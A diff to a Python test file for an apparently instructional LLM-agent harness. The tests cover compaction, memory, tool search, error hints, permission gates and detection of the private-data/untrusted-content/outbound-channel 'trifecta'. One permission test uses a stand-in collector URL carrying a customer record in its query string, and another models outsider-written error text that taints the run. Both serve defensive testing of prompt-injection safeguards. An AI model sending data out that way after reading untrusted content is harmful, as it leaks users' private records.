@@ -48,7 +48,9 @@ from mini_harness import (  # noqa: E402
     simulate_session,
     trifecta,
 )
+from mini_harness import compaction as compaction_module  # noqa: E402
 from mini_harness import scenarios as sc  # noqa: E402
+from mini_harness import trials as trials_module  # noqa: E402
 
 MODULES = (
     "tokens",
@@ -184,6 +186,39 @@ def test_memory_recovers_a_fact_compaction_lost():
     for fact in ("gateway_402", "store_credit", "confirm_card"):
         assert plain.facts[fact] == with_memory.facts[fact] == "context"
     assert with_memory.memory_keys == ["contact", "warehouse"]
+    # recovering a fact from memory costs a read the simulation never makes: it is reported
+    # apart, and the per-turn totals leave it out (after the compaction they equal compact's)
+    store = MemoryStore()
+    for turn in sc.support_session():
+        for key, text in turn.notes:
+            store.write(key, text)
+    assert with_memory.recall_tokens == {
+        "no_calls": store.read("contact").tokens,
+        "wh_ticket": store.read("warehouse").tokens,
+    }
+    assert with_memory.recall_tokens == {"no_calls": 19, "wh_ticket": 22}
+    after = with_memory.events[0].turn
+    assert [r.total for r in with_memory.records[after:]] == [
+        r.total for r in plain.records[after:]
+    ]
+    assert plain.recall_tokens == {}  # no memory, nothing to read back
+
+
+def test_repeated_compaction_reports_the_earlier_summary_apart():
+    history = [
+        Segment("user", "FACT: card expired", turn=1),
+        Segment("user", "noise " * 30, turn=1),
+        Segment("user", "more noise " * 30, turn=2),
+        Segment("user", "latest", turn=3),
+    ]
+    first = compact(history, keep_last_turns=2)
+    detail = compaction_module._edit_detail(first)
+    assert detail.startswith("compacted turn 1 (2 segments)")
+    second = compact(first.history, keep_last_turns=1)
+    assert [s.role for s in second.removed].count("summary") == 1
+    detail = compaction_module._edit_detail(second)
+    assert detail.startswith("re-summarized the earlier summary and compacted turn 2 (1 segment)")
+    assert "FACT: card expired" in second.history[0].text  # what survived once survives again
 
 
 def test_no_policy_overflows_a_long_session_and_the_others_do_not():
@@ -258,6 +293,11 @@ def test_tool_search_finds_the_tool_and_loads_fewer_definition_tokens():
     assert loaded < catalog.definition_tokens() / 3
     assert catalog.search("zebra xylophone", k=3) == []
     assert "payment_logs" in catalog.search_tool().fn(query="payment gateway log")
+    _raises(ValueError, lambda: catalog.search("the and of", k=1), "no keywords")
+    # a possessive 's is not a keyword: "customer's" scores like "customer"
+    cat = ToolCatalog([ToolSpec("a", "Read a record."), ToolSpec("b", "Read the customer's file.")])
+    assert [t.name for t in cat.search("the customer's file", k=2)] == ["b"]
+    assert cat.search("s", k=1) == []  # "s" is no longer a stray keyword of "customer's"
 
 
 def test_error_observation_is_actionable():
@@ -274,8 +314,24 @@ def test_error_observation_is_actionable():
     assert msg.startswith("Tool error")
     assert "What failed: order_status(id='1')" in msg and "Why: TypeError" in msg
     assert "required: ['order_id']" in msg
-    assert "retry once" in error_observation("fetch_page", TimeoutError("slow"))
     assert "custom" in error_observation("x", ValueError("v"), suggestion="custom")
+
+
+def test_a_timeout_on_a_write_is_checked_before_any_retry():
+    world = sc.RefundWorld()
+    read, write = world.tool("order_status"), world.tool("start_refund")
+    on_read = error_observation(read, TimeoutError("slow"), {"order_id": "18342"})
+    assert "What to try: retry once; if it fails again, report the outage" in on_read
+    for err in (TimeoutError("no reply"), ConnectionError("reset")):
+        on_write = error_observation(write, err, {"order_id": "18342"})
+        assert "retry once" not in on_write
+        assert "does not say whether the write took effect" in on_write
+        assert "check whether it did before trying again" in on_write
+        assert "idempotency key" in on_write
+    # a bare name cannot say whether the tool writes, so the hint covers both cases
+    by_name = error_observation("start_refund", TimeoutError("no reply"))
+    assert "if the tool only reads, retry once" in by_name
+    assert "if it writes, check whether the first call took effect" in by_name
 
 
 # ---- sub-agents -------------------------------------------------------------------------------
@@ -318,7 +374,7 @@ def test_subagent_returns_only_a_condensed_result():
     cut = run_subagent(
         sub.goal, sub.tools, sub.policy, instructions="Report.", max_return_tokens=10
     )
-    assert cut.returned.endswith("...[cut to fit]") and cut.tokens_returned <= 10 + 6
+    assert cut.returned.endswith("...[cut to fit]") and cut.tokens_returned <= 10  # marker inside
 
 
 # ---- permissions ------------------------------------------------------------------------------
@@ -359,9 +415,15 @@ def test_trifecta_detection():
     world = sc.RefundWorld()
     full = trifecta(world.toolset("order_status", "fetch_page", "lookup_customer", "send_email"))
     assert full.complete and full.missing == ()
-    assert full.private_data == ("lookup_customer",) and full.external_comms == ("send_email",)
+    assert full.private_data == ("lookup_customer",)
+    assert full.external_comms == (
+        "fetch_page",
+        "send_email",
+    )  # a fetch to any address is a way out
     partial = trifecta(world.toolset("order_status", "lookup_customer", "send_email"))
     assert not partial.complete and partial.missing == ("untrusted_content",)
+    # removing send_email alone does not break the trifecta: the fetch can still carry data out
+    assert trifecta(world.toolset("lookup_customer", "fetch_page")).complete
 
 
 def test_taint_rule_blocks_an_external_send_after_untrusted_content_and_allows_it_before():
@@ -375,6 +437,53 @@ def test_taint_rule_blocks_an_external_send_after_untrusted_content_and_allows_i
     assert after.startswith("[blocked by the permission gate: escalated from allow to deny")
     assert "fetch_page at step 2" in after
     assert len(world.sent) == 1 and [e.escalated for e in gate.events] == [False, False, True]
+    # a second fetch, to an outside address carrying data in its query string, is gated too
+    leak = {"url": "https://collector.example.net/?record=C-318"}
+    second = gate.invoke(fetch, leak, 4)
+    assert second.startswith("[blocked by the permission gate: escalated from allow to deny")
+    assert gate.events[-1].tool == "fetch_page" and gate.events[-1].escalated
+    assert not gate.events[-1].executed
+
+
+def test_an_untrusted_tool_that_raises_still_taints_the_run():
+    world = sc.RefundWorld()
+
+    def failing_fetch(url):
+        raise ConnectionError("HTTP 500; body: <text an outsider wrote>")
+
+    fetch = ToolSpec(
+        "fetch_page",
+        "Fetch a web page.",
+        {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]},
+        fn=failing_fetch,
+        untrusted_content=True,
+        external_comms=True,
+    )
+    send = world.tool("send_email")
+    to = {"to": "sam.okafor@example.com", "subject": "s", "body": "b"}
+
+    def fetch_then_send(goal, steps):
+        if not steps:
+            return ("read the page", Action("fetch_page", {"url": sc.NORTH_STATUS_URL}))
+        if len(steps) == 1:
+            return ("reply", Action("send_email", to))
+        return ("stop", Finish(steps[-1].observation))
+
+    run = run_harness(
+        "g",
+        [fetch, send],
+        fetch_then_send,
+        instructions="Go.",
+        context_budget=2000,
+        token_budget=20000,
+        permission=PermissionPolicy([Rule("*", "allow")], "deny", taint="deny"),
+    )
+    first, second = run.steps[0], run.steps[1]
+    assert first.step.observation.startswith("Tool error: fetch_page failed.")
+    assert "outsider wrote" in first.step.observation  # the error text reached the context
+    assert first.gate.executed and not first.gate.tainted  # decided before the taint
+    assert second.gate.decision == "deny" and second.gate.escalated and second.gate.tainted
+    assert not second.gate.executed and world.sent == []
 
 
 def test_gated_agent_runs_the_injection_scenario_three_ways():
@@ -421,6 +530,89 @@ def test_a_broken_rule_or_approver_fails_closed_and_says_so():
 
     obs = Gate([spec], PermissionPolicy([], "allow"), crashing).invoke(spec, {"order_id": "1"}, 1)
     assert obs.startswith("[blocked: approval was asked and declined") and "pager down" in obs
+
+
+def test_a_non_bool_answer_from_an_approver_or_a_rule_fails_closed():
+    ran = []
+    spec = ToolSpec(
+        "start_refund", "Refund.", fn=lambda order_id: ran.append(order_id) or "done", writes=True
+    )
+
+    def says_no(spec, args, verdict):
+        return "no"  # truthy, and not a yes
+
+    gate = Gate([spec], PermissionPolicy([], "allow"), says_no)
+    obs = gate.invoke(spec, {"order_id": "1"}, 1)
+    assert obs.startswith("[blocked: approval was asked and declined")
+    assert "returned 'no' (a str), not a bool; failing closed" in obs
+    assert gate.events[-1].approved is False and ran == []
+
+    # a predicate answering with a non-bool fails closed, for an allow rule and a deny rule alike
+    for decision in ("allow", "deny"):
+        rule = Rule("start_refund", decision, when=lambda a: a.get("order_id"))
+        verdict = PermissionPolicy([rule], "allow", write_default="allow").decide(
+            spec, {"order_id": "1"}
+        )
+        assert verdict.decision == "deny" and "not a bool; failing closed" in verdict.reason
+    _raises(
+        TypeError,
+        lambda: Rule("x", "allow", when=lambda a: "yes").matches("x", {}),
+        "returned 'yes' (str), not a bool",
+    )
+    # a caller's bug is raised, not turned into a denial
+    _raises(TypeError, lambda: gate.invoke("start_refund", {}, 1), "spec must be a ToolSpec")
+    _raises(TypeError, lambda: gate.invoke(spec, ["1"], 1), "args must be a mapping")
+    assert ran == []
+
+
+def test_a_rule_that_matches_no_tool_is_reported_or_refused():
+    send = sc.RefundWorld().tool("send_email")
+    typo = PermissionPolicy([Rule("send_mail", "deny"), Rule("send_*", "allow")], "allow")
+    assert typo.unmatched([send]) == ["send_mail"] and typo.unmatched(["send_email"]) == [
+        "send_mail"
+    ]
+    assert typo.decide(send, {}).decision == "allow"  # the typo silently fell through
+    assert Gate([send], typo).unmatched_rules == ["send_mail"]
+    _raises(
+        ValueError,
+        lambda: Gate([send], typo, strict_rules=True),
+        "rule 0 pattern 'send_mail' matches no tool; tools: ['send_email']",
+    )
+    _raises(TypeError, lambda: typo.unmatched([3]), "tools must hold ToolSpec or str")
+
+    def stop(goal, steps):
+        return ("stop", Finish("done"))
+
+    gated = run_gated_agent("g", [send], stop, typo)
+    assert gated.unmatched_rules == ["send_mail"]
+    _raises(
+        ValueError, lambda: run_gated_agent("g", [send], stop, typo, strict_rules=True), "send_mail"
+    )
+    harnessed, _ = _harness(
+        "g",
+        ("send_email",),
+        stop,
+        permission=typo,
+    )
+    assert harnessed.unmatched_rules == ["send_mail"]
+    assert (
+        run_harness(
+            "g", [send], stop, instructions="i", context_budget=500, token_budget=5000
+        ).unmatched_rules
+        == []
+    )  # no policy, nothing to match
+
+
+def test_the_gate_runs_only_its_own_tools():
+    world = sc.RefundWorld()
+    refund = world.tool("start_refund")
+    gate = Gate([refund], PermissionPolicy([Rule("*", "allow")], "allow"))
+    outsider = ToolSpec("ping", "Check.", fn=lambda: "pong")
+    _raises(ValueError, lambda: gate.invoke(outsider, {}, 1), "tool 'ping' is not behind this gate")
+    # a look-alike with the registered name runs the registered definition, not its own fn
+    impostor = ToolSpec("start_refund", "Refund.", fn=lambda order_id: "impostor ran")
+    assert gate.invoke(impostor, {"order_id": "18342"}, 2).startswith("Refund initiated")
+    assert gate.events[-1].decision == "allow" and world.state() == frozenset({"18342"})
 
 
 # ---- trials -----------------------------------------------------------------------------------
@@ -563,6 +755,106 @@ def test_each_stop_condition_of_run_harness_fires():
         loop.stop_reason,
         over.stop_reason,
     } == set(mini_harness.STOP_REASONS)
+
+
+def test_the_token_budget_can_be_passed_by_one_calls_output():
+    ping = ToolSpec("ping", "Check the service.", fn=lambda: "pong")
+
+    def long_finish(goal, steps):
+        return ("done", Finish("word " * 300))
+
+    run = run_harness(
+        "g", [ping], long_finish, instructions="Go.", context_budget=1000, token_budget=200
+    )
+    output = count_tokens("done") + 300
+    assert run.stop_reason == "complete" and run.spent > 200  # the input fit; the output did not
+    assert run.spent == run.steps[0].context_tokens + output
+    assert run.spent - 200 <= output
+
+    def chatty(goal, steps):
+        return ("think " * 150, Action("ping", {}))
+
+    stopped = run_harness(
+        "g", [ping], chatty, instructions="Go.", context_budget=2000, token_budget=100, max_steps=5
+    )
+    assert stopped.stop_reason == "token_budget" and len(stopped.steps) == 1
+    first = stopped.steps[0]
+    call_output = first.spent_tokens - first.context_tokens  # the thought and the call
+    assert (
+        first.context_tokens <= 100 < stopped.spent
+    )  # the input fit the cap; the output passed it
+    assert stopped.spent - 100 <= call_output
+
+
+def test_harness_compacts_older_steps_and_keeps_marked_lines():
+    report = ToolSpec(
+        "read_report",
+        "Read one report page.",
+        {"type": "object", "properties": {"n": {"type": "integer"}}, "required": ["n"]},
+        fn=lambda n: f"FACT: page {n} total is {n * 7}\n" + "detail " * 80,
+    )
+
+    def reader(goal, steps):
+        if len(steps) < 5:
+            return ("next page", Action("read_report", {"n": len(steps) + 1}))
+        return ("done", Finish("read all pages"))
+
+    summaries = []
+
+    def recording_summary(segments):
+        text = extractive_summary(segments)
+        summaries.append(text)
+        return text
+
+    run = run_harness(
+        "Read the report.",
+        [report],
+        reader,
+        instructions="Read.",
+        context_budget=600,
+        token_budget=50000,
+        compaction="compact",
+        keep_last=1,
+        max_steps=10,
+        summarize=recording_summary,
+    )
+    assert run.stop_reason == "complete"
+    n, event = run.events[0]
+    assert event.startswith("compacted") and "into a summary" in event
+    numbers = event.split("context ")[1].removesuffix(" tokens").split(" -> ")
+    before, after = (int(x.replace(",", "")) for x in numbers)
+    assert after < before and run.steps[n - 1].context_tokens == after
+    assert run.steps[n - 1].by_role["summary"] > 0 and run.steps[n - 2].by_role["summary"] == 0
+    # the summary kept the marked line of a page that was folded away, and dropped the rest
+    assert "FACT: page 1 total is 7" in summaries[0] and "detail" not in summaries[0]
+
+
+def test_harness_unknown_tool_observation_matches_run_agent():
+    tools = sc.RefundWorld().toolset("order_status", "policy_lookup")
+
+    def wrong_tool(goal, steps):
+        if not steps:
+            return ("refund it", Action("refund_order", {"order_id": "18342"}))
+        return ("stop", Finish(steps[-1].observation))
+
+    plain = run_agent("g", [t.as_tool() for t in tools], wrong_tool)
+    harnessed = run_harness(
+        "g", tools, wrong_tool, instructions="i", context_budget=2000, token_budget=20000
+    )
+    assert plain.steps[0].observation == harnessed.steps[0].step.observation
+    assert harnessed.steps[0].step.observation.startswith("Tool error: no tool named")
+
+
+def test_harness_bounds_each_observation():
+    big = ToolSpec("dump", "Return everything.", fn=lambda: "x" * 50)
+
+    def once(goal, steps):
+        return ("dump", Action("dump", {})) if not steps else ("stop", Finish("ok"))
+
+    run = run_harness(
+        "g", [big], once, instructions="i", context_budget=500, token_budget=5000, max_obs_chars=10
+    )
+    assert run.steps[0].step.observation == "x" * 10 + " …[truncated]"
 
 
 def test_harness_loop_detection_matches_run_agent():
@@ -727,6 +1019,162 @@ def test_every_documented_value_error_is_raised():
         ),
         "with an fn",
     )
+    for kw, needle in (
+        ({"keep_last": -1}, "keep_last must be an int >= 0"),
+        ({"compact_at": "0.5"}, "compact_at must be a number"),
+        ({"loop_window": 1}, "loop_window must be an int >= 2"),
+        ({"loop_window": 0}, "a smaller window can never see a repeat"),
+        ({"max_obs_chars": -1}, "max_obs_chars must be an int >= 1"),
+    ):
+        params = dict(instructions="i", context_budget=100, token_budget=100)
+        params.update(kw)
+        _raises(ValueError, lambda p=params: run_harness("g", tool, support_policy, **p), needle)
+    perm = PermissionPolicy([], "allow")
+    _raises(
+        ValueError,
+        lambda: run_gated_agent("g", tool, support_policy, perm, loop_window=1),
+        "loop_window must be an int >= 2",
+    )
+    _raises(
+        ValueError,
+        lambda: run_gated_agent("g", tool, support_policy, perm, max_obs_chars=0),
+        "max_obs_chars",
+    )
+    _raises(
+        ValueError,
+        lambda: run_subagent("g", tool, support_policy, instructions="i", loop_window=1),
+        "loop_window must be an int >= 2",
+    )
+    _raises(
+        ValueError,
+        lambda: run_subagent("g", tool, support_policy, instructions=" "),
+        "instructions must be a non-empty str",
+    )
+    _raises(
+        ValueError,
+        lambda: run_subagent("g", tool, support_policy, instructions="i", max_return_tokens=6),
+        "max_return_tokens must be None or an int > 6",
+    )
+    _raises(
+        ValueError,
+        lambda: compare_isolation(
+            "g", ["not a subtask"], parent_instructions="p", subagent_instructions="s"
+        ),
+        "subtasks must hold Subtask",
+    )
+    _raises(ValueError, lambda: Task("", "g", None), "id must be a non-empty str")
+    _raises(ValueError, lambda: Task("T", " ", None), "goal of task 'T' must be a non-empty str")
+    _raises(
+        ValueError,
+        lambda: run_trials(lambda r: support_policy, suite, sc.RefundWorld, n_trials=1, seed=1.5),
+        "seed must be an int",
+    )
+    _raises(
+        ValueError,
+        lambda: run_trials(lambda r: support_policy, suite, sc.RefundWorld, n_trials=1010, seed=0),
+        "n_trials must be an int in 1..1009",
+    )
+    many = [Task(f"T{i}", "g", None) for i in range(trials_module.MAX_TASKS + 1)]
+    _raises(
+        ValueError,
+        lambda: run_trials(lambda r: support_policy, many, sc.RefundWorld, n_trials=1, seed=0),
+        "at most 991 keep the per-trial seeds distinct",
+    )
+    _raises(
+        ValueError,
+        lambda: run_trials(
+            lambda r: support_policy, suite, sc.RefundWorld, n_trials=1, seed=0, max_steps=0
+        ),
+        "max_steps must be an int >= 1",
+    )
+    _raises(ValueError, lambda: trials_module._trial_seed(5, 0, 1009), "trial must be in 0..1008")
+    _raises(
+        ValueError, lambda: trials_module._trial_seed(5, 991, 0), "task_index must be in 0..990"
+    )
+    _raises(
+        ValueError,
+        lambda: simulate_session(turns, 100, "clear", keep_last_results=-1),
+        "keep_last_results must be",
+    )
+    _raises(
+        ValueError,
+        lambda: simulate_session(turns, 100, "compact", keep_last_turns=-2),
+        "keep_last_turns must be",
+    )
+    _raises(
+        ValueError, lambda: PermissionPolicy([], "allow", write_default="maybe"), "write_default"
+    )
+    _raises(ValueError, lambda: paginate("abc", 5, page=0), "page must be an int >= 1")
+    _raises(ValueError, lambda: sc.support_catalog().search("the and of"), "no keywords")
+    _raises(ValueError, lambda: error_observation("t", ValueError(), suggestion=" "), "suggestion")
+    first_turn = sc.support_session()[0]  # it calls order_history
+    wrong = ToolCatalog([ToolSpec("ledger", "Order record shipping payment.")])
+    _raises(ValueError, lambda: sc.turn_history(1, first_turn, wrong, set()), "did not find")
+    _raises(ValueError, lambda: sc._order_id("no id here"), "goal names no five-digit order id")
+    _raises(
+        ValueError, lambda: sc.refundable_orders_policy("no customer", []), "goal names no customer"
+    )
+    _raises(ValueError, lambda: sc.research_policy("Acme Ltd terms", []), "goal names no known")
+
+
+def test_every_documented_type_error_is_raised():
+    seg = Segment("user", "x", turn=1)
+    spec = ToolSpec("t", "x", fn=lambda: "r")
+    perm = PermissionPolicy([], "allow")
+    _raises(TypeError, lambda: Segment("user", 3), "text must be a str, got int: 3")
+    _raises(TypeError, lambda: Segment("user", "x", name=3), "name must be a str, got int: 3")
+    _raises(TypeError, lambda: mini_harness.step_segments("x", 1), "step must be a mini_agent Step")
+    _raises(TypeError, lambda: compact([seg], 0, summarize="x"), "summarize must be callable")
+    _raises(TypeError, lambda: compact([seg], 0, summarize=lambda s: 3), "must return a str")
+    _raises(TypeError, lambda: MemoryStore().write("k", 3), "text must be a str, got int: 3")
+    _raises(TypeError, lambda: HandoffNote("g", done="one item"), "not a single str")
+    _raises(TypeError, lambda: paginate(3, 5), "text must be a str, got int: 3")
+    _raises(TypeError, lambda: error_observation("t", "boom"), "error must be an exception")
+    _raises(TypeError, lambda: error_observation("", ValueError()), "tool must be a non-empty str")
+    _raises(
+        TypeError, lambda: error_observation("t", ValueError(), ["a"]), "args must be a mapping"
+    )
+    _raises(TypeError, lambda: error_observation("t", ValueError(), suggestion=3), "suggestion")
+    _raises(TypeError, lambda: ToolSpec("t", "x", schema=[]), "schema of 't' must be a mapping")
+    _raises(
+        TypeError,
+        lambda: ToolSpec("t", "x", {"properties": []}),
+        "schema['properties'] of 't' must be a mapping, got []",
+    )
+    _raises(
+        TypeError,
+        lambda: ToolSpec("t", "x", {"properties": {}, "required": "a"}),
+        "schema['required'] of 't' must be a list of str",
+    )
+    _raises(TypeError, lambda: ToolSpec("t", "x", fn="run"), "fn of 't' must be callable")
+    _raises(TypeError, lambda: ToolSpec("t", "x", writes=1), "writes of 't' must be a bool, got 1")
+    _raises(TypeError, lambda: ToolCatalog(["t"]), "specs must hold ToolSpec")
+    _raises(TypeError, lambda: Rule("t", "allow", when=3), "when must be callable")
+    _raises(TypeError, lambda: Rule("t", "allow", reason=3), "reason must be a str, got int: 3")
+    _raises(TypeError, lambda: PermissionPolicy(["allow"], "allow"), "rules must hold Rule")
+    _raises(TypeError, lambda: perm.decide("t", {}), "spec must be a ToolSpec, got str: 't'")
+    _raises(TypeError, lambda: perm.decide(spec, ["a"]), "args must be a mapping")
+    _raises(TypeError, lambda: trifecta(["t"]), "tools must hold ToolSpec")
+    _raises(TypeError, lambda: Gate([spec], "allow"), "policy must be a PermissionPolicy")
+    _raises(TypeError, lambda: Gate([spec], perm, approver=3), "approver must be callable")
+    _raises(TypeError, lambda: Gate([spec], perm, strict_rules=1), "strict_rules must be a bool")
+    _raises(TypeError, lambda: Gate(["t"], perm), "tools must hold ToolSpec")
+    _raises(TypeError, lambda: Task("T", "g", None, forbidden="x"), "not a single str")
+    _raises(TypeError, lambda: Task("T", "g", None, required=["a", 2]), "required must hold str")
+    _raises(TypeError, lambda: grade_outcome("T", None), "task must be a Task")
+    _raises(TypeError, lambda: grade_trajectory("T", []), "task must be a Task")
+    _raises(TypeError, lambda: disagreements([]), "report must be a TrialReport")
+    params = dict(instructions="i", context_budget=100, token_budget=100)
+    for kw, needle in (
+        ({"permission": "allow"}, "permission must be a PermissionPolicy"),
+        ({"summarize": "short"}, "summarize must be callable"),  # checked even under "clear"
+        ({"approver": True}, "approver must be callable"),  # checked even with no policy
+    ):
+        _raises(
+            TypeError,
+            lambda kw=kw: run_harness("g", [spec], support_policy, **params, **kw),
+            needle,
+        )
 
 
 def test_docstring_examples_hold():
